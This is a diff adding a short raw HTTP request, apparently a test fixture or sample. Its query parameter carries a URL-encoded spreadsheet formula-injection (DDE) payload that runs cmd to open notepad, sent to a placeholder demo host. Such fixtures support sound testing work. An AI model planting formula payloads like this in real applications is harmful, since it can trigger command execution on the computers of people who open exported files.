@@ -1,0 +1,4 @@
+GET /a?q=%3Dcmd|'%20/C%20notepad'!A0 HTTP/1.1
+Host: demo.example.com
+Connection: close
+
